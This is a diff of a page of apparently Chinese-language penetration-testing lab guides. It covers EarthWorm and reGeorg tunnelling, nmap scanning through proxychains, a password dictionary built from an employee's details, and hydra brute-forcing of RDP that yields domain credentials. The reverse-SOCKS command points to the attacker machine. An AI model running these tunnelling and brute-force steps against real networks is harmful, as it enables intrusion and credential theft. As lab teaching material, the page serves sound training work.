+         alt="EarthWorm 隧道代理：（1）本地1088与8088做端口转发 配图 22"
+         
+         loading="lazy" decoding="async" width="66" height="31"/>
+</a>
 </p>
 <h4 id="2上传earthworm的linux版">（2）上传EarthWorm的Linux版</h4><p>新建Linux终端，输入以下命令并按回车，使用scp命令由根目录下的<code>tools</code>文件夹的ew文件至使用202.1.10.57的/bin目录，同时使用如下图所示。</p>
 <div class="highlight"><div class="chroma">
@@ -899,14 +769,12 @@ srvany.exe和lcx.exe，必须是同级目录才能安装并启动自定义服务
 <pre tabindex="0" class="chroma"><code class="language-gdscript3" data-lang="gdscript3"><span class="line"><span class="cl"><span class="n">scp</span> <span class="o">/</span><span class="n">tools</span><span class="o">/</span><span class="n">ew</span> <span class="n">test</span><span class="err">@</span><span class="mf">202.1</span><span class="o">.</span><span class="mf">10.57</span><span class="p">:</span><span class="o">/</span><span class="n">bin</span>
 </span></span></code></pre></td></tr></table>
 </div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-639db23b3160.webp">
-        <img src="/images/security/sec-639db23b3160.webp"
-             alt="EarthWorm 隧道代理：（2）上传EarthWorm的Linux版 配图 23"
-             
-             loading="lazy" decoding="async" width="1440" height="79"/>
-    </a>
-</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-639db23b3160.webp">
+    <img src="/images/security/sec-639db23b3160.webp"
+         alt="EarthWorm 隧道代理：（2）上传EarthWorm的Linux版 配图 23"
+         
+         loading="lazy" decoding="async" width="1440" height="79"/>
+</a>
 </p>
 <blockquote>
 <p>注：由第六单元的6.2子任务，利用SUID方式提权添加test用户为root权限，密码为Com.1234。</p>
@@ -920,14 +788,12 @@ srvany.exe和lcx.exe，必须是同级目录才能安装并启动自定义服务
 <pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">ssh test@202.1.10.57
 </span></span></code></pre></td></tr></table>
 </div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-3e267d0fc3ec.webp">
-        <img src="/images/security/sec-3e267d0fc3ec.webp"
-             alt="EarthWorm 隧道代理：（2）上传EarthWorm的Linux版 配图 24"
-             
-             loading="lazy" decoding="async" width="373" height="115"/>
-    </a>
-</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-3e267d0fc3ec.webp">
+    <img src="/images/security/sec-3e267d0fc3ec.webp"
+         alt="EarthWorm 隧道代理：（2）上传EarthWorm的Linux版 配图 24"
+         
+         loading="lazy" decoding="async" width="373" height="115"/>
+</a>
 </p>
 <h4 id="3执行反向代理-1">（3）执行反向代理</h4><p>输入以下命令并按下回车，使用chmod命令给予/bin目录下的ew文件执行权限，同时使用EarthWorm工具做socks代理连接攻击机1-kali Linux的端口8088，如下图所示。</p>
 <div class="highlight"><div class="chroma">
@@ -938,14 +804,12 @@ srvany.exe和lcx.exe，必须是同级目录才能安装并启动自定义服务
 <pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">ew  -s rssocks -d 67.220.91.30 -e 8088
 </span></span></code></pre></td></tr></table>
 </div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-5b60450d60b6.webp">
-        <img src="/images/security/sec-5b60450d60b6.webp"
-             alt="EarthWorm 隧道代理：（3）执行反向代理 配图 25"
-             
-             loading="lazy" decoding="async" width="583" height="87"/>
-    </a>
-</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-5b60450d60b6.webp">
+    <img src="/images/security/sec-5b60450d60b6.webp"
+         alt="EarthWorm 隧道代理：（3）执行反向代理 配图 25"
+         
+         loading="lazy" decoding="async" width="583" height="87"/>
+</a>
 </p>
 <h4 id="4通过隧道代理使用nmap扫描内网地址-1">（4）通过隧道代理使用NMAP扫描内网地址</h4><p>新建终端输入以下命令并按回车，使用proxychians代理nmap工具绕过防火墙ICMP限制，并扫描指定范围的端口，如下图所示。</p>
 <div class="highlight"><div class="chroma">
@@ -956,14 +820,12 @@ srvany.exe和lcx.exe，必须是同级目录才能安装并启动自定义服务
 <pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">proxychains nmap -Pn -sT -p 21,22,23,25,80，135,139,445,3306,3389 10.0.18.22
 </span></span></code></pre></td></tr></table>
 </div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-9423563f849e.webp">
-        <img src="/images/security/sec-9423563f849e.webp"
-             alt="EarthWorm 隧道代理：（4）通过隧道代理使用NMAP扫描内网地址 配图 26"
-             
-             loading="lazy" decoding="async" width="917" height="164"/>
-    </a>
-</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-9423563f849e.webp">
+    <img src="/images/security/sec-9423563f849e.webp"
+         alt="EarthWorm 隧道代理：（4）通过隧道代理使用NMAP扫描内网地址 配图 26"
+         
+         loading="lazy" decoding="async" width="917" height="164"/>
+</a>
 </p>
 <blockquote>
 <p>注：需等待几分钟，因隧道代理减缓了nmap的扫描速度。
@@ -972,14 +834,12 @@ srvany.exe和lcx.exe，必须是同级目录才能安装并启动自定义服务
 -p=指定端口范围</p>
 </blockquote>
 <p>得出结果10.0.18.22存在端口有139、139、445、3389四个端口，比windows多个3389端口，推测windows server限制由DMZ区访问内网的3389端口，而Linux server则未做该限制，如下图所示。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-bc79e0a84278.webp">
-        <img src="/images/security/sec-bc79e0a84278.webp"
-             alt="EarthWorm 隧道代理：（4）通过隧道代理使用NMAP扫描内网地址 配图 27"
-             
-             loading="lazy" decoding="async" width="623" height="320"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-bc79e0a84278.webp">
+    <img src="/images/security/sec-bc79e0a84278.webp"
+         alt="EarthWorm 隧道代理：（4）通过隧道代理使用NMAP扫描内网地址 配图 27"
+         
+         loading="lazy" decoding="async" width="623" height="320"/>
+</a>
 </p>
 <p>输入以下命令并按回车，使用proxychians代理rdesktop远程10.0.18.22，验证是否可正常访问RDP服务，如下图所示。</p>
 <div class="highlight"><div class="chroma">
@@ -990,24 +850,20 @@ srvany.exe和lcx.exe，必须是同级目录才能安装并启动自定义服务
 <pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">proxychains rdesktop 10.0.18.22
 </span></span></code></pre></td></tr></table>
 </div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-653e3e5d1239.webp">
-        <img src="/images/security/sec-653e3e5d1239.webp"
-             alt="EarthWorm 隧道代理：（4）通过隧道代理使用NMAP扫描内网地址 配图 28"
-             
-             loading="lazy" decoding="async" width="848" height="281"/>
-    </a>
-</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-653e3e5d1239.webp">
+    <img src="/images/security/sec-653e3e5d1239.webp"
+         alt="EarthWorm 隧道代理：（4）通过隧道代理使用NMAP扫描内网地址 配图 28"
+         
+         loading="lazy" decoding="async" width="848" height="281"/>
+</a>
 </p>
 <p>当显示【Do you trust this certificate （yes/no）?】，显示证书信息发现该内网主机为域用户，域名为【zhida.com】，计算机名为【jishu】，使用ctrl+z结束远程，如下图所示。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-b34c936cf208.webp">
-        <img src="/images/security/sec-b34c936cf208.webp"
-             alt="EarthWorm 隧道代理：（4）通过隧道代理使用NMAP扫描内网地址 配图 29"
-             
-             loading="lazy" decoding="async" width="862" height="419"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-b34c936cf208.webp">
+    <img src="/images/security/sec-b34c936cf208.webp"
+         alt="EarthWorm 隧道代理：（4）通过隧道代理使用NMAP扫描内网地址 配图 29"
+         
+         loading="lazy" decoding="async" width="862" height="419"/>
+</a>
 </p>
 <blockquote>
 <p>注：因不知域用户的账户和密码，需要继续进行信息搜索。</p>
@@ -1021,24 +877,20 @@ srvany.exe和lcx.exe，必须是同级目录才能安装并启动自定义服务
 <pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">cd C:\Users\Administrator\Desktop
 </span></span></code></pre></td></tr></table>
 </div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-a25c14f1d4d9.webp">
-        <img src="/images/security/sec-a25c14f1d4d9.webp"
-             alt="EarthWorm 隧道代理：（4）通过隧道代理使用NMAP扫描内网地址 配图 30"
-             
-             loading="lazy" decoding="async" width="533" height="36"/>
-    </a>
-</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-a25c14f1d4d9.webp">
+    <img src="/images/security/sec-a25c14f1d4d9.webp"
+         alt="EarthWorm 隧道代理：（4）通过隧道代理使用NMAP扫描内网地址 配图 30"
+         
+         loading="lazy" decoding="async" width="533" height="36"/>
+</a>
 </p>
 <p>分别输入dir和【dir /a】命令并按回车，分别查看administrator桌面的文件，当使用【dir /a】命令时发现一个隐藏文件【xiaowang.conntact.lnk】，如下图所示。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-1db9426b3489.webp">
-        <img src="/images/security/sec-1db9426b3489.webp"
-             alt="EarthWorm 隧道代理：（4）通过隧道代理使用NMAP扫描内网地址 配图 31"
-             
-             loading="lazy" decoding="async" width="610" height="566"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-1db9426b3489.webp">
+    <img src="/images/security/sec-1db9426b3489.webp"
+         alt="EarthWorm 隧道代理：（4）通过隧道代理使用NMAP扫描内网地址 配图 31"
+         
+         loading="lazy" decoding="async" width="610" height="566"/>
+</a>
 </p>
 <blockquote>
 <p>注：dir /a为显示隐藏文件。</p>
@@ -1052,14 +904,12 @@ srvany.exe和lcx.exe，必须是同级目录才能安装并启动自定义服务
 <pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">xcopy /h xiaowang.contact.lnk C:\Users\test\Desktop\ 
 </span></span></code></pre></td></tr></table>
 </div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-88ceef1556a2.webp">
-        <img src="/images/security/sec-88ceef1556a2.webp"
-             alt="EarthWorm 隧道代理：（4）通过隧道代理使用NMAP扫描内网地址 配图 32"
-             
-             loading="lazy" decoding="async" width="759" height="95"/>
-    </a>
-</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-88ceef1556a2.webp">
+    <img src="/images/security/sec-88ceef1556a2.webp"
+         alt="EarthWorm 隧道代理：（4）通过隧道代理使用NMAP扫描内网地址 配图 32"
+         
+         loading="lazy" decoding="async" width="759" height="95"/>
+</a>
 </p>
 <blockquote>
 <p>注：xcopy /h 复制具有隐藏文件和系统文件属性的文件。</p>
@@ -1073,47 +923,39 @@ srvany.exe和lcx.exe，必须是同级目录才能安装并启动自定义服务
 <pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">attrib -h xiaowang.contact.lnk
 </span></span></code></pre></td></tr></table>
 </div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-db879f8a2d75.webp">
-        <img src="/images/security/sec-db879f8a2d75.webp"
-             alt="EarthWorm 隧道代理：（4）通过隧道代理使用NMAP扫描内网地址 配图 33"
-             
-             loading="lazy" decoding="async" width="679" height="233"/>
-    </a>
-</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-db879f8a2d75.webp">
+    <img src="/images/security/sec-db879f8a2d75.webp"
+         alt="EarthWorm 隧道代理：（4）通过隧道代理使用NMAP扫描内网地址 配图 33"
+         
+         loading="lazy" decoding="async" width="679" height="233"/>
+</a>
 </p>
 <blockquote>
 <p>注：使用attrib命令的-h参数指定文件去除文件隐藏属性。</p>
 </blockquote>
 <p>双击打开【xiaowang.contact.lnk】文件，发现内容为运维测试人员的相关信息，如运维测试人员所属公司、姓名【xiaowang】、所属职务、电子邮箱为【xiaowang@zhida.com】和电话【8046732】，如下图所示。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-c42b64bd8156.webp">
-        <img src="/images/security/sec-c42b64bd8156.webp"
-             alt="EarthWorm 隧道代理：（4）通过隧道代理使用NMAP扫描内网地址 配图 34"
-             
-             loading="lazy" decoding="async" width="678" height="609"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-c42b64bd8156.webp">
+    <img src="/images/security/sec-c42b64bd8156.webp"
+         alt="EarthWorm 隧道代理：（4）通过隧道代理使用NMAP扫描内网地址 配图 34"
+         
+         loading="lazy" decoding="async" width="678" height="609"/>
+</a>
 </p>
 <p>单击【姓名和电子邮件】选项卡，除上述相关信息外，发现其中昵称可能为员工号【A0107】，如下图所示。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-887f278ff709.webp">
-        <img src="/images/security/sec-887f278ff709.webp"
-             alt="EarthWorm 隧道代理：（4）通过隧道代理使用NMAP扫描内网地址 配图 35"
-             
-             loading="lazy" decoding="async" width="676" height="608"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-887f278ff709.webp">
+    <img src="/images/security/sec-887f278ff709.webp"
+         alt="EarthWorm 隧道代理：（4）通过隧道代理使用NMAP扫描内网地址 配图 35"
+         
+         loading="lazy" decoding="async" width="676" height="608"/>
+</a>
 </p>
 <p>单击【工作】选项卡，该内容为运维测试人员的所属办公室【302】、所属部门【技术部】，其中所属部门【技术部】与发现远程连接10.0.18.22显示证书信息的计算机名为【jishu】相同，如下图所示。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-6938d845d184.webp">
-        <img src="/images/security/sec-6938d845d184.webp"
-             alt="EarthWorm 隧道代理：（4）通过隧道代理使用NMAP扫描内网地址 配图 36"
-             
-             loading="lazy" decoding="async" width="678" height="612"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-6938d845d184.webp">
+    <img src="/images/security/sec-6938d845d184.webp"
+         alt="EarthWorm 隧道代理：（4）通过隧道代理使用NMAP扫描内网地址 配图 36"
+         
+         loading="lazy" decoding="async" width="678" height="612"/>
+</a>
 </p>
 <blockquote>
 <p>注：猜测10.0.18.22内网机器可能为xiaowang用户。</p>
@@ -1127,14 +969,12 @@ srvany.exe和lcx.exe，必须是同级目录才能安装并启动自定义服务
 <pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">vim password.txt
 </span></span></code></pre></td></tr></table>
 </div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-95cc09bfe237.webp">
-        <img src="/images/security/sec-95cc09bfe237.webp"
-             alt="EarthWorm 隧道代理：（4）通过隧道代理使用NMAP扫描内网地址 配图 37"
-             
-             loading="lazy" decoding="async" width="282" height="55"/>
-    </a>
-</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-95cc09bfe237.webp">
+    <img src="/images/security/sec-95cc09bfe237.webp"
+         alt="EarthWorm 隧道代理：（4）通过隧道代理使用NMAP扫描内网地址 配图 37"
+         
+         loading="lazy" decoding="async" width="282" height="55"/>
+</a>
 </p>
 <p>对password.txt文件进行编辑添加相应的密码字典，按【i】键启用编辑模式，并输入以下密码组合，尝试对上述运维测试人员信息进行密码字典组合，如下图所示。</p>
 <div class="highlight"><div class="chroma">
@@ -1173,27 +1013,23 @@ srvany.exe和lcx.exe，必须是同级目录才能安装并启动自定义服务
 </span></span><span class="line"><span class="cl">Xw@A0107.
 </span></span></code></pre></td></tr></table>
 </div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-aa4d2949713f.webp">
-        <img src="/images/security/sec-aa4d2949713f.webp"
-             alt="EarthWorm 隧道代理：（4）通过隧道代理使用NMAP扫描内网地址 配图 38"
-             
-             loading="lazy" decoding="async" width="870" height="385"/>
-    </a>
-</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-aa4d2949713f.webp">
+    <img src="/images/security/sec-aa4d2949713f.webp"
+         alt="EarthWorm 隧道代理：（4）通过隧道代理使用NMAP扫描内网地址 配图 38"
+         
+         loading="lazy" decoding="async" width="870" height="385"/>
+</a>
 </p>
 <blockquote>
 <p>注：尝试进行密码组合，如：员工号+电话、姓名大小全拼+邮箱、姓名+集团名等等。</p>
 </blockquote>
 <p>编辑完成后，按下【Esc】键，退出编辑模式，输入 【:wq!】 命令并按下回车键，保存并退出文件编辑模式，如下图所示。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-7f8e5a063cb7.webp">
-        <img src="/images/security/sec-7f8e5a063cb7.webp"
-             alt="EarthWorm 隧道代理：（4）通过隧道代理使用NMAP扫描内网地址 配图 39"
-             
-             loading="lazy" decoding="async" width="66" height="31"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-7f8e5a063cb7.webp">
+    <img src="/images/security/sec-7f8e5a063cb7.webp"
+         alt="EarthWorm 隧道代理：（4）通过隧道代理使用NMAP扫描内网地址 配图 39"
+         
+         loading="lazy" decoding="async" width="66" height="31"/>
+</a>
 </p>
 <p>输入以下命令并按回车，使用hydra工具进行暴力破解10.0.18.22的rdp，尝试使用域账户【xiaowang@zhida.com】去暴力破解域用户的密码，如下图所示。</p>
 <div class="highlight"><div class="chroma">
@@ -1204,24 +1040,20 @@ srvany.exe和lcx.exe，必须是同级目录才能安装并启动自定义服务
 <pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">proxychains hydra -l xiaowang@zhida.com -P password.txt   10.0.18.22 rdp
 </span></span></code></pre></td></tr></table>
 </div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-96a22dfbe504.webp">
-        <img src="/images/security/sec-96a22dfbe504.webp"
-             alt="EarthWorm 隧道代理：（4）通过隧道代理使用NMAP扫描内网地址 配图 40"
-             
-             loading="lazy" decoding="async" width="966" height="363"/>
-    </a>
-</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-96a22dfbe504.webp">
+    <img src="/images/security/sec-96a22dfbe504.webp"
+         alt="EarthWorm 隧道代理：（4）通过隧道代理使用NMAP扫描内网地址 配图 40"
+         
+         loading="lazy" decoding="async" width="966" height="363"/>
+</a>
 </p>
 <p>爆破后的结果为域账户【xiaowang@zhida.com】，域密码为【Xw@A0107.】，如下图所示。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-1080b120ad32.webp">
-        <img src="/images/security/sec-1080b120ad32.webp"
-             alt="EarthWorm 隧道代理：（4）通过隧道代理使用NMAP扫描内网地址 配图 41"
-             
-             loading="lazy" decoding="async" width="1003" height="319"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-1080b120ad32.webp">
+    <img src="/images/security/sec-1080b120ad32.webp"
+         alt="EarthWorm 隧道代理：（4）通过隧道代理使用NMAP扫描内网地址 配图 41"
+         
+         loading="lazy" decoding="async" width="1003" height="319"/>
+</a>
 </p>
 <p>输入以下命令并按回车，为了验证所爆破出的管理员口令是否正确，使用proxychians代理rdesktop远程10.0.18.22，如下图所示。</p>
 <div class="highlight"><div class="chroma">
@@ -1232,34 +1064,28 @@ srvany.exe和lcx.exe，必须是同级目录才能安装并启动自定义服务
 <pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">proxychains rdesktop -u xiaowang@zhida.com -p Xw@A0107. 10.0.18.22 -g 800x600
 </span></span></code></pre></td></tr></table>
 </div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-3600507865c8.webp">
-        <img src="/images/security/sec-3600507865c8.webp"
-             alt="EarthWorm 隧道代理：（4）通过隧道代理使用NMAP扫描内网地址 配图 42"
-             
-             loading="lazy" decoding="async" width="1005" height="235"/>
-    </a>
-</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-3600507865c8.webp">
+    <img src="/images/security/sec-3600507865c8.webp"
+         alt="EarthWorm 隧道代理：（4）通过隧道代理使用NMAP扫描内网地址 配图 42"
+         
+         loading="lazy" decoding="async" width="1005" height="235"/>
+</a>
 </p>
 <p>当显示【Do you trust this certificate （yes/no）?】，输入yes并按回车，弹出目标服务器的远程桌面窗口，等待用户相关配置，至到进入桌面，同时发现该主机为域用户，域名为zhida.com，如下图所示。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-d0b866c2752c.webp">
-        <img src="/images/security/sec-d0b866c2752c.webp"
-             alt="EarthWorm 隧道代理：（4）通过隧道代理使用NMAP扫描内网地址 配图 43"
-             
-             loading="lazy" decoding="async" width="765" height="412"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-d0b866c2752c.webp">
+    <img src="/images/security/sec-d0b866c2752c.webp"
+         alt="EarthWorm 隧道代理：（4）通过隧道代理使用NMAP扫描内网地址 配图 43"
+         
+         loading="lazy" decoding="async" width="765" height="412"/>
+</a>
 </p>
 <p>发现可成功远程目标机器，如下图所示。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-e59cedfcd633.webp">
-        <img src="/images/security/sec-e59cedfcd633.webp"
-             alt="EarthWorm 隧道代理：（4）通过隧道代理使用NMAP扫描内网地址 配图 44"
-             
-             loading="lazy" decoding="async" width="661" height="531"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-e59cedfcd633.webp">
+    <img src="/images/security/sec-e59cedfcd633.webp"
+         alt="EarthWorm 隧道代理：（4）通过隧道代理使用NMAP扫描内网地址 配图 44"
+         
+         loading="lazy" decoding="async" width="661" height="531"/>
+</a>
 </p>
 <h2 id="实验结论">【实验结论】</h2><p>通过上述操作，分别通过在Windows服务器和Linux服务器使用隧道代理，进行横向扫描内网，爆破口令目标机器得出域账户和密码，了解并掌握如何使用EarthWorm隧道代理工具。</p>
 ]]></content:encoded>
@@ -1286,14 +1112,12 @@ reGeorgSocksProxy由服务端和客户端两部分组成，服务端有php、asp
 <p>注：Proxifier3.42工具已放置实验攻击端主机桌面的实验工具文件夹中，需学员自行完成安装。</p>
 </blockquote>
 <h2 id="实验拓扑">【实验拓扑】</h2><p>实验拓扑如图所示。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-3c00ff8e0e3c.webp">
-        <img src="/images/security/sec-3c00ff8e0e3c.webp"
-             alt="reGeorg 隐秘隧道搭建：【实验拓扑】 配图 1"
-             
-             loading="eager" decoding="async" fetchpriority="high" width="633" height="229"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-3c00ff8e0e3c.webp">
+    <img src="/images/security/sec-3c00ff8e0e3c.webp"
+         alt="reGeorg 隐秘隧道搭建：【实验拓扑】 配图 1"
+         
+         loading="eager" decoding="async" fetchpriority="high" width="633" height="229"/>
+</a>
 </p>
 <h2 id="实验思路">【实验思路】</h2><ol>
 <li>服务器访问tunnel.nosocket.php网页。</li>
@@ -1301,140 +1125,110 @@ reGeorgSocksProxy由服务端和客户端两部分组成，服务端有php、asp
 <li>设置代理。</li>
 <li>远程连接内网主机。</li>
 </ol>
-<h2 id="实验步骤">【实验步骤】</h2><h4 id="1-登录拓扑图中间的服务器用户名密码administratorcom1234双击桌面左侧phpstudyexe图标开启phpstudy程序如图所示单击phpstudy界面的启动按钮启动phpstudy如图所示">（1） 登录拓扑图中间的服务器，用户名/密码：administrator/com.1234。双击桌面左侧phpStudy.exe图标，开启phpStudy程序，如图所示。单击phpStudy界面的【启动】按钮，启动phpStudy，如图所示。</h4><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-543537c9b571.webp">
-        <img src="/images/security/sec-543537c9b571.webp"
-             alt="reGeorg 隐秘隧道搭建：（1） 登录拓扑图中间的服务器，用户名/密码：administrator/com.123…"
-             
-             loading="lazy" decoding="async" width="742" height="573"/>
-    </a>
-</div>
+<h2 id="实验步骤">【实验步骤】</h2><h3 id="1-登录拓扑图中间的服务器用户名密码administratorcom1234双击桌面左侧phpstudyexe图标开启phpstudy程序如图所示单击phpstudy界面的启动按钮启动phpstudy如图所示">（1） 登录拓扑图中间的服务器，用户名/密码：administrator/com.1234。双击桌面左侧phpStudy.exe图标，开启phpStudy程序，如图所示。单击phpStudy界面的【启动】按钮，启动phpStudy，如图所示。</h3><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-543537c9b571.webp">
+    <img src="/images/security/sec-543537c9b571.webp"
+         alt="reGeorg 隐秘隧道搭建：（1） 登录拓扑图中间的服务器，用户名/密码：administrator/com.123…"
+         
+         loading="lazy" decoding="async" width="742" height="573"/>
+</a>
 </p>
-<h4 id="2-登录拓扑图右侧的内网主机用户名密码administratorcom1234双击桌面左侧firefox图标进入火狐浏览器如图所示">（2） 登录拓扑图右侧的内网主机，用户名/密码：administrator/com.1234。双击桌面左侧Firefox图标，进入火狐浏览器，如图所示。</h4><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-bab00b114530.webp">
-        <img src="/images/security/sec-bab00b114530.webp"
-             alt="reGeorg 隐秘隧道搭建：（2） 登录拓扑图右侧的内网主机，用户名/密码：administrator/com.12…"
-             
-             loading="lazy" decoding="async" width="103" height="136"/>
-    </a>
-</div>
+<h4 id="2-登录拓扑图右侧的内网主机用户名密码administratorcom1234双击桌面左侧firefox图标进入火狐浏览器如图所示">（2） 登录拓扑图右侧的内网主机，用户名/密码：administrator/com.1234。双击桌面左侧Firefox图标，进入火狐浏览器，如图所示。</h4><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-bab00b114530.webp">
+    <img src="/images/security/sec-bab00b114530.webp"
+         alt="reGeorg 隐秘隧道搭建：（2） 登录拓扑图右侧的内网主机，用户名/密码：administrator/com.12…"
+         
+         loading="lazy" decoding="async" width="103" height="136"/>
+</a>
 </p>
-<h4 id="3-地址栏中输入192168100101tunnelnosocketphp访问服务器搭建的网站页面回显如图所示">（3） 地址栏中输入192.168.100.101/tunnel.nosocket.php，访问服务器搭建的网站，页面回显如图所示。</h4><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-0c903efaf1cc.webp">
-        <img src="/images/security/sec-0c903efaf1cc.webp"
-             alt="reGeorg 隐秘隧道搭建：（3） 地址栏中输入192.168.100.101/tunnel.nosocket.ph…"
-             
-             loading="lazy" decoding="async" width="1311" height="186"/>
-    </a>
-</div>
+<h4 id="3-地址栏中输入192168100101tunnelnosocketphp访问服务器搭建的网站页面回显如图所示">（3） 地址栏中输入192.168.100.101/tunnel.nosocket.php，访问服务器搭建的网站，页面回显如图所示。</h4><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-0c903efaf1cc.webp">
+    <img src="/images/security/sec-0c903efaf1cc.webp"
+         alt="reGeorg 隐秘隧道搭建：（3） 地址栏中输入192.168.100.101/tunnel.nosocket.ph…"
+         
+         loading="lazy" decoding="async" width="1311" height="186"/>
+</a>
 </p>
-<h4 id="4-登录拓扑图左侧的攻击端主机用户名密码administratorcom1234双击桌面左侧regeorg文件夹在文件夹内空白处按住shift键的同时单击鼠标右键选中快捷菜单的在此处打开命令窗口进入命令窗口执行命令python-regeorgsocksproxypy--l-19216812217--p-8080--u-http19216812218tunnelnosocketphp执行攻击脚本如图所示">（4） 登录拓扑图左侧的攻击端主机，用户名/密码：administrator/com.1234。双击桌面左侧reGeorg文件夹，在文件夹内空白处按住shift键的同时单击鼠标右键，选中快捷菜单的【在此处打开命令窗口】，进入命令窗口，执行命令python reGeorgSocksProxy.py -l 192.168.122.17 -p 8080 -u http://192.168.122.18/tunnel.nosocket.php，执行攻击脚本，如图所示。</h4><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-df1a7300151f.webp">
-        <img src="/images/security/sec-df1a7300151f.webp"
-             alt="reGeorg 隐秘隧道搭建：（4） 登录拓扑图左侧的攻击端主机，用户名/密码：administrator/com.1…"
-             
-             loading="lazy" decoding="async" width="1236" height="796"/>
-    </a>
-</div>
+<h4 id="4-登录拓扑图左侧的攻击端主机用户名密码administratorcom1234双击桌面左侧regeorg文件夹在文件夹内空白处按住shift键的同时单击鼠标右键选中快捷菜单的在此处打开命令窗口进入命令窗口执行命令python-regeorgsocksproxypy--l-19216812217--p-8080--u-http19216812218tunnelnosocketphp执行攻击脚本如图所示">（4） 登录拓扑图左侧的攻击端主机，用户名/密码：administrator/com.1234。双击桌面左侧reGeorg文件夹，在文件夹内空白处按住shift键的同时单击鼠标右键，选中快捷菜单的【在此处打开命令窗口】，进入命令窗口，执行命令python reGeorgSocksProxy.py -l 192.168.122.17 -p 8080 -u http://192.168.122.18/tunnel.nosocket.php，执行攻击脚本，如图所示。</h4><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-df1a7300151f.webp">
+    <img src="/images/security/sec-df1a7300151f.webp"
+         alt="reGeorg 隐秘隧道搭建：（4） 登录拓扑图左侧的攻击端主机，用户名/密码：administrator/com.1…"
+         
+         loading="lazy" decoding="async" width="1236" height="796"/>
+</a>
 </p>
